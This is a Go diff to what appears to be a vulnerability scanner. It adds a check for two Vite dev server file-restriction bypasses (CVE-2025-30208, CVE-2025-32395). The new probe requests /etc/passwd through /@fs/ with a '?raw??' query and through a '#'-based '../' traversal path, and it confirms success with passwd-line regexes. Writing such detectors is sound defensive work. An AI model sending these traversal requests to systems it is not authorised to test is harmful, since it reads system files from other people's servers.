@@ -158,7 +158,17 @@ const (
 	ruleViteWSRead      = "app.vite.cve-2026-39363"
 	ruleViteDenyRead    = "app.vite.cve-2026-39364"
 	ruleViteDenyDoubled = "app.vite.cve-2023-34092"
+	ruleViteRawQuery    = "app.vite.cve-2025-30208"
+	ruleViteHash        = "app.vite.cve-2025-32395"
 )
+
+// viteAllowed is the first directory of the allow list Vite's 403 page
+// names: "... outside of Vite serving allow list.<br/><br/>- /srv<br/>".
+var viteAllowed = regexp.MustCompile(`allow list\.(?:<br/>|\s)*- (/[^<\s]*)`)
+
+// viteModulePasswd is /etc/passwd's root line inside the module Vite
+// serves for ?raw: export default "root:x:0:0:...".
+var viteModulePasswd = regexp.MustCompile(`root:[^:"\\]*:0:0:`)
 
 // ViteFiles checks Vite dev servers exposed to the network for two ways
 // past the server.fs restrictions, without reading a file:
@@ -180,22 +190,32 @@ const (
 //     a path with a double slash (//.env). A HEAD request for it answered
 //     200 with the file's type (not the app's page, which is HTML) where
 //     the plain path is refused.
+//   - CVE-2025-30208 (before 6.2.3, 6.1.2, 6.0.12, 5.4.15, 4.5.10): files
+//     outside the project, which /@fs/ refuses, are served with ?raw??.
+//   - CVE-2025-32395 (before 6.2.6, 6.1.5, 6.0.15, 5.4.18, 4.5.13): a #
+//     in the request's path (which Node passes on) skips the check, so
+//     /@fs/<allowed>/#/../../etc/passwd climbs out (the allowed directory
+//     from the list the 403 names).
+//
+// The last two can't be shown with HEAD (Vite refuses it there), so they
+// read /etc/passwd, after /@fs/etc/passwd itself is refused (403).
 //
 // Measured against Vite 7.3.1 (39363, 39364), 6.4.1 (39363), 4.3.8
-// (34092), and 7.3.2, 6.4.2, and 4.3.9 (fixed).
+// (34092), 6.2.2 (30208, 32395), 6.2.3 and 6.2.5 (32395), and 7.3.2,
+// 6.4.2, 4.3.9, and 6.2.6 (fixed).
 type ViteFiles struct{}
 
 func (ViteFiles) Meta() engine.Meta {
 	return engine.Meta{
 		ID:   "apps.vite-files",
-		Name: "Vite dev server file restrictions bypassed (CVE-2026-39363, CVE-2026-39364, CVE-2023-34092)",
+		Name: "Vite dev server file restrictions bypassed (CVE-2026-39363, CVE-2026-39364, CVE-2023-34092, CVE-2025-30208, CVE-2025-32395)",
 		Description: "On Vite dev servers, asks the HMR WebSocket's fetchModule for a file outside the project that " +
-			"doesn't exist, and sends HEAD requests for denied .env files with ?raw and at //: whether the server.fs " +
-			"restrictions are skipped, without reading a file.",
+			"doesn't exist, sends HEAD requests for denied .env files with ?raw and at //, and asks /@fs/ for " +
+			"/etc/passwd with ?raw?? and through a #: whether the server.fs restrictions are skipped.",
 		Phase:         engine.PhaseActive,
 		Intrusiveness: engine.Safe,
 		Tags:          []string{"apps", "node", "files"},
-		Rules:         []string{ruleViteWSRead, ruleViteDenyRead, ruleViteDenyDoubled},
+		Rules:         []string{ruleViteWSRead, ruleViteDenyRead, ruleViteDenyDoubled, ruleViteRawQuery, ruleViteHash},
 	}
 }
 
@@ -211,6 +231,9 @@ func (ViteFiles) Run(ctx context.Context, env *engine.Env) error {
 			env.Emit(*f)
 		}
 		for _, f := range probeViteDeny(ctx, env, base) {
+			env.Emit(f)
+		}
+		for _, f := range probeViteFS(ctx, env, base) {
 			env.Emit(f)
 		}
 		return nil
@@ -329,4 +352,62 @@ func probeViteDeny(ctx context.Context, env *engine.Env, base string) []finding.
 		return out
 	}
 	return nil
+}
+
+// probeViteFS asks /@fs/ for /etc/passwd, which it must refuse, then with
+// ?raw?? (CVE-2025-30208) and through a # (CVE-2025-32395).
+func probeViteFS(ctx context.Context, env *engine.Env, base string) []finding.Finding {
+	u, err := url.Parse(base)
+	if err != nil {
+		return nil
+	}
+	get := func(rawPath string) *httpx.Exchange {
+		req, err := http.NewRequestWithContext(ctx, http.MethodGet, u.Scheme+"://"+u.Host+"/", nil)
+		if err != nil {
+			return nil
+		}
+		path, query, _ := strings.Cut(rawPath, "?")
+		req.URL.Opaque, req.URL.RawQuery = path, query // sent as written: the # too
+		req.Header.Set("Accept", "*/*")
+		ex, err := env.HTTP.Do(req)
+		if err != nil {
+			return nil
+		}
+		return ex
+	}
+	fs := strings.TrimSuffix(u.Path, "/") + "/@fs"
+	plain := get(fs + "/etc/passwd")
+	if plain == nil || plain.Response.StatusCode != http.StatusForbidden {
+		return nil // not refused (or not served): nothing to bypass
+	}
+	// The # bypass starts in an allowed directory: the first the 403 names.
+	allowed := "/yawast"
+	if m := viteAllowed.FindSubmatch(plain.Body); m != nil {
+		allowed = strings.TrimSuffix(string(m[1]), "/")
+	}
+	var out []finding.Finding
+	for _, try := range []struct{ rule, path, how string }{
+		{ruleViteRawQuery, fs + "/etc/passwd?raw??", "with ?raw??"},
+		{ruleViteHash, fs + allowed + "/#/" + strings.Repeat("../", strings.Count(allowed, "/")+1) + "etc/passwd", "through a # in the path"},
+	} {
+		ex := get(try.path)
+		if ex == nil || ex.Response.StatusCode != http.StatusOK {
+			continue
+		}
+		m := viteModulePasswd.Find(ex.Body)
+		if m == nil {
+			m = passwdLine.Find(ex.Body)
+		}
+		if m == nil {
+			continue
+		}
+		ev := ex.Evidence()
+		ev.Payload = try.path
+		ev.Highlight = string(m)
+		ev.Related = []finding.Exchange{plain.Exchange("/@fs/etc/passwd itself: refused")}
+		ev.Data = map[string]string{"shown": "/etc/passwd, outside the project and refused at /@fs/etc/passwd (403), was served " + try.how}
+		out = append(out, finding.Finding{RuleID: try.rule, Confidence: finding.ConfidenceCertain,
+			Location: finding.Location{URL: u.Scheme + "://" + u.Host + fs + "/", Method: http.MethodGet}, Evidence: ev})
+	}
+	return out
 }
